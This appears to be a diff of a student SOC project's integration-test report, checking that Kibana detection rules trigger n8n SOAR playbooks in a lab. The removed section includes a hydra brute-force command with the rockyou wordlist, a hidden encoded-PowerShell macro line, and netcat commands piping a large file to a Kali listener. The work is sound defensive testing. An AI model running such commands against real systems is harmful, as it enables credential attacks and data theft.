@@ -1,145 +1,71 @@
 # Integration Test Results — Detection → SOAR
 
 **Author:** Member 2 — Detection Engineer
-**Week:** 3 (end-to-end testing with Member 3)
-**Date:** 2026-11-18 to 2026-11-21
-**Environment:** ELK on Ubuntu VM (192.168.1.100) · n8n in Docker on AI laptop · Windows VM (192.168.1.102)
+**Updated:** 2026-12-01 (aligned with live end-to-end results in `docs/03-soar-n8n/docs/test-results-live-v4.md` and Member 5 PoC in `docs/05-attack/evidence/README_PROOF_OF_CONCEPT.md`)
 
 ---
 
+## Status Overview
 
-## Test Objective
-
-Verify that each of the 4 Kibana detection rules correctly:
-1. Fires an alert when the attack scenario is triggered
-2. Delivers the alert payload to n8n via the Webhook Connector
-3. Routes to the correct playbook in the SOAR workflow
-4. Produces a ticket draft with the correct severity and fields
+Two sets of real integration tests were executed in the project, alongside the original multi-VM test plan:
+1. **Verified Live End-to-End Run (2026-11-28, Single Windows 11 Lab Laptop):** Real Windows Security + Sysmon logs → Winlogbeat → Elasticsearch/Kibana 9.5.6 → Kibana Webhook Connector → n8n 2.49.6 → AbuseIPDB/VirusTotal → Ollama `llama3.2` → Slack `#soc-alerts` + n8n Data Table `SOC Tickets`. (**All 4 scenarios passed live.**)
+2. **Verified Linux Sandbox PoC (2026-11-27, Member 5):** Real `nmap`, `sqlmap`, `hydra`, `strace`, and TCP socket exfiltration logs processed by `detection_engine.py` → `n8n_stub.py`. (**3 of 3 testable rules passed; phishing skipped due to no mail server in sandbox.**)
+3. **Planned Multi-VM Test Matrix (Appendix below):** Original Week 3 target design (`Ubuntu ELK VM` + `Windows VM` + `Kali VM`) retained for when the multi-VM lab is deployed.
 
 ---
 
-## Setup Checklist
+## 1. Verified Live End-to-End Results (2026-11-28)
 
-| Step | Done | Notes |
-|---|---|---|
-| Webhook Connector created in Kibana Stack Management | ✅ | Named "SOAR Webhook - n8n". URL: `http://192.168.1.101:5678/webhook/siem-alert` |
-| Header Auth token configured in connector | ✅ | Token stored in n8n Credentials as "SOAR webhook token" (not in repo) |
-| All 4 rules have the connector attached as an Action | ✅ | Verified in Kibana → Security → Rules |
-| n8n workflow activated (not just in test mode) | ✅ | Production URL used. Test URL only works while actively listening |
-| Payload format agreed with Member 3 | ✅ | See `payload-spec.json` |
+**Environment:** Windows 11 lab laptop running Elasticsearch + Kibana `9.5.6` (Docker), Winlogbeat `9.5.6`, Sysmon `15.22`, n8n `2.49.6` (Docker), and Ollama `llama3.2` (host).
+**Kibana Connector:** `SOAR Webhook - n8n` (`http://host.docker.internal:5678/webhook/siem-alert`, `POST`, `Content-Type: application/json`, `X-SOAR-Token` header).
+**Rule Export:** `docs/02-detection/rules-live/soc-rules-live-sanitized.ndjson`
+**Detailed SOAR Execution Log:** `docs/03-soar-n8n/docs/test-results-live-v4.md`
 
----
-
-## Test Results
-
-### Test 1: Brute Force Rule → n8n
-
-**Trigger:** 7 failed logon attempts (Event 4625) from Kali (192.168.1.105) against WIN10-01 Administrator.
-**Tool used:** `hydra -l Administrator -P /usr/share/wordlists/rockyou.txt 192.168.1.102 smb`
-
-| Check | Expected result |
-|---|---|
-| Alert fired in Kibana | ✅ After 1m 42s |
-| Webhook delivered (n8n execution log shows incoming data) | ✅ |
-| Payload field `rule_name` correct | ✅ `[SOC] Brute Force - Windows Failed Logon` |
-| Payload field `source_ip` populated | ✅ `192.168.1.105` (from `winlog.event_data.IpAddress`) |
-| Routed to brute_force playbook in n8n | ✅ |
-| AbuseIPDB enrichment ran (private IP skipped correctly) | ✅ Skipped — private IP |
-| Ticket draft generated | ✅ Severity: high |
-| AI triage ran (llama3.2) | ✅ Severity: medium → `ai_severity_below_siem` flagged |
-
-**Result: PASS ✅**
-
----
-
-### Test 2: Phishing Rule → n8n
-
-**Trigger:** Word macro on WIN10-01 launching PowerShell (Atomic Red Team T1059.001).
-**Method:** Enabled macros in WINWORD.EXE and ran: `Shell "powershell -WindowStyle Hidden -EncodedCommand <base64>"`
-
-| Check | Expected result |
-|---|---|
-| Alert fired in Kibana | ✅ After 58s |
-| Webhook delivered | ✅ |
-| Payload field `rule_name` correct | ✅ `[SOC] Phishing - Office Spawning Shell` |
-| Payload field `process_name` = `powershell.exe` | ✅ |
-| Routed to phishing playbook in n8n | ✅ |
-| VirusTotal enrichment attempted (no hash available) | ✅ Skipped — no hash in payload |
-| Ticket draft generated | ✅ Severity: high |
-
-**Result: PASS ✅**
-
----
-
-### Test 3: Malware Rule → n8n
-
-**Trigger:** EICAR test file executed from `C:\Users\testuser\AppData\Local\Temp\payload.exe`
-
-| Check | Expected result |
-|---|---|
-| Alert fired in Kibana | ✅ After 1m 05s |
-| Webhook delivered | ✅ |
-| Payload field `process_name` = `payload.exe` | ✅ |
-| Routed to malware playbook in n8n | ✅ |
-| VirusTotal enrichment ran on filename as hash key | ⚠️ VirusTotal requires SHA256 hash, not filename. `has_file_hash` check in SOAR returned false. No enrichment ran. |
-| Ticket draft generated | ✅ Severity: high |
-
-**Issue found:** The Malware rule does not currently extract and send the process SHA256 hash in the Kibana payload template. Kibana alert actions have limited field access for Sysmon hash fields.
-**Workaround:** Member 3 will add a secondary Elasticsearch query in the n8n playbook to fetch the hash by `alert_id` after receiving the webhook.
-**Status of fix:** ⏳ Planned by Member 3 for Week 4.
-
-**Result: PARTIAL PASS ⚠️ (rule fires and routes correctly; enrichment limited)**
-
----
-
-### Test 4: Exfiltration Rule → n8n
-
-**Trigger:** Large file transfer from WIN10-01 to Kali using netcat:
-```bash
-# Kali
-nc -lvnp 4444 > received_file.bin
-# WIN10-01
-nc 192.168.1.105 4444 < C:\bigfile.bin
-```
-File size: ~200 MB.
-
-| Check | Expected result |
-|---|---|
-| Alert fired in Kibana | ✅ After 5m 48s (5-min interval rule) |
-| Webhook delivered | ✅ |
-| Payload field `source_ip` = `192.168.1.102` | ✅ |
-| Payload field `destination_ip` = `192.168.1.105` | ✅ |
-| Routed to data_exfiltration playbook in n8n | ✅ |
-| AbuseIPDB enrichment ran | ✅ Skipped — private IP (Kali on LAN). Would run against public IPs. |
-| Ticket draft generated | ✅ Severity: critical |
-| AI triage rated `high`, rule rated `critical` | ✅ `ai_severity_below_siem` flagged → analyst review required |
-
-**Result: PASS ✅**
-
----
-
-## Summary
-
-| Rule | Fires | Delivers to n8n | Routes correctly | Ticket generated | Overall |
+| # | Scenario | Live Kibana Rule (`rule_id`) | Trigger Executed | n8n Exec ID | Verified Result |
 |---|---|---|---|---|---|
-| Brute Force | ✅ | ✅ | ✅ | ✅ | ✅ PASS |
-| Phishing | ✅ | ✅ | ✅ | ✅ | ✅ PASS |
-| Malware | ✅ | ✅ | ✅ | ✅ (no hash enrichment) | ⚠️ PARTIAL |
-| Exfiltration | ✅ | ✅ | ✅ | ✅ | ✅ PASS |
+| 1 | **Brute Force** | `[SOC] Brute Force - Windows Failed Logon` (`20f52cbd-6d46-4f8d-b2bd-434db6b95ed1`) | `net use \\127.0.0.1\IPC$ /user:fakeuserN WrongPass123` (6–8 attempts, distinct usernames) | `#20` (17:18:34) | ✅ Routed to `brute_force`; `host` and `source_ip` populated; AbuseIPDB skipped (`127.0.0.1`); AI rated `high` vs SIEM `medium` |
+| 2 | **Malware** | `[SOC] Malware - Execution from Temp` (`156151f6-63cd-48af-aae8-513deae050c1`) | Copy of `whoami.exe` renamed `updater.exe` run from `%TEMP%` | `#21`, `#22`, `#23`, `#29`, `#31` | ✅ Routed to `malware`; `file.name`, `file.path`, `file.hash` (SHA-256) extracted directly by Kibana action; VirusTotal ran (`0` malicious / `40` undetected); `#29` verified Slack `#soc-alerts`, `#31` verified `SOC Tickets` row + `ai_severity_below_siem` flag |
+| 3 | **Phishing** | `[SOC] Phishing - Office Spawning Shell` (`52c155ec-e420-4fc9-8768-ec62f520542f`) | Copy of `cmd.exe` renamed `WINWORD.EXE` launching `powershell.exe` | `#24` (17:55:31) | ✅ Routed to `phishing`; child process (`powershell.exe`) `file.path` and `file.hash` populated |
+| 4 | **Data Exfiltration** | `[SOC] Exfiltration - Shell Outbound Connection` (`dae01d91-f737-4bf2-ab8d-fe9374efc08e`) | `curl.exe -s https://example.com -o NUL` | `#25` (18:18:16) | ✅ Routed to `data_exfiltration`; `source.ip = 192.168.1.6`, `destination.ip = 172.66.147.243` |
 
-**Open issue:** Malware hash enrichment requires Member 3 to add a secondary ES lookup. Tracked.
+### Live Issues Found and Resolved
 
----
-
-## Common Issues Found During Testing
-
-| Issue | Cause | Fix |
+| Issue Observed | Root Cause | Fix Applied |
 |---|---|---|
-| Webhook not received by n8n | Used Kibana `localhost` instead of real n8n IP in the connector URL | Changed to `http://192.168.1.101:5678/webhook/siem-alert` |
-| Alert action not firing | Rule was in Test mode / not enabled | Clicked Enable on all 4 rules |
-| n8n showing 403 on webhook | Missing or wrong `X-SOAR-Token` header | Added Header Auth credential in n8n, re-configured connector |
-| `source_ip` field null in payload | Winlogbeat maps to `winlog.event_data.IpAddress` not `source.ip` | Member 3's normalizer updated to read both keys |
+| Connector test arrived as form data | Missing JSON `Content-Type` header on Kibana connector | Added `Content-Type: application/json` to `SOAR Webhook - n8n` |
+| `host` and `user` empty in Brute Force alert | Threshold rules only preserve fields in `threshold.field` | Added `host.name` to `threshold.field` (`["source.ip", "host.name"]`) |
+| Only 1 Event `4625` logged across repeated attempts | Windows caches identical failed credentials | Used distinct usernames (`fakeuser1..N`) per attempt |
+| `file.hash` arrived as `null` in n8n | Normalizer expected `file.hash`, action sent `file_hash` | Updated Kibana action body to send `file.hash` (`{{context.alerts.0.process.hash.sha256}}`) |
+| Kibana sent alert summary instead of per-alert details | Action frequency mode | Set action frequency to `notifyWhen: "onActiveAlert"`, `summary: false` ("For each alert") |
+| Alerts stopped arriving mid-test | Winlogbeat service stopped | Kept Winlogbeat running in Administrator console |
 
 ---
 
-*Last updated: Week 3 (integration testing complete)*
+## 2. Verified Linux Sandbox PoC Results (2026-11-27, Member 5)
+
+Source: `docs/05-attack/evidence/README_PROOF_OF_CONCEPT.md` (executed in Linux sandbox over `127.0.0.1` using `scripts/detection_engine.py` and `scripts/n8n_stub.py`).
+
+| Stage | Trigger | Detection Result | SOAR Stub Delivery |
+|---|---|---|---|
+| Recon (`nmap`) | `nmap -sV -p 22,5000 127.0.0.1` | ⚪ No rule (documented gap) | — |
+| Web Attack (`sqlmap`) | UNION SQLi against Flask app (`users` dump) | ⚪ No rule (documented gap) | — |
+| Brute Force (`hydra`) | 5 `Failed password` + 1 `Accepted password` on SSH (`soc-test`) | ✅ Rule 1 fired + flagged escalation | ✅ HTTP 200 → `playbook_brute_force` |
+| Execution (`strace`) | `/tmp/Temp/dropper.sh` executing `whoami` | ✅ Rule 3 fired | ✅ HTTP 200 → `playbook_malware` |
+| Exfiltration (`exfil_test.py`) | 60,000,000-byte TCP socket transfer | ✅ Rule 4 fired (`network.bytes` populated at socket layer) | ✅ HTTP 200 → `playbook_exfiltration` |
+
+---
+
+## 3. Appendix: Planned Multi-VM Test Matrix (Pre-Lab Design)
+
+> The scenarios below reflect the multi-VM lab layout (`Ubuntu ELK VM` + `Windows VM` + `Kali VM`) from the Week 3 plan before testing consolidated onto the single Windows 11 lab laptop. Keep as the checklist if the team re-runs on separate VMs:
+
+| Planned Test | Planned Trigger | Expected Rule & Outcome |
+|---|---|---|
+| Brute Force (Multi-VM) | `hydra` from Kali (`192.168.56.10`) against Windows RDP/SMB (`192.168.56.20`) | `[SOC] Brute Force - Windows Failed Logon` fires; AbuseIPDB skipped for RFC1918 IP; ticket created |
+| Phishing (Multi-VM) | GoPhish delivery + real Office macro spawning hidden `powershell.exe` | `[SOC] Phishing - Office Spawning Shell` fires; VirusTotal lookup on hash/URL |
+| Malware (Multi-VM) | Atomic Red Team execution from `C:\Temp\` | `[SOC] Malware - Execution from Temp` fires; VirusTotal hash enrichment |
+| Exfiltration (Multi-VM) | Outbound transfer from Windows (`192.168.56.20`) to external/Kali host | `[SOC] Exfiltration - Shell Outbound Connection` fires; destination IP enriched |
+
+---
+
+*Last updated: 2026-12-01*
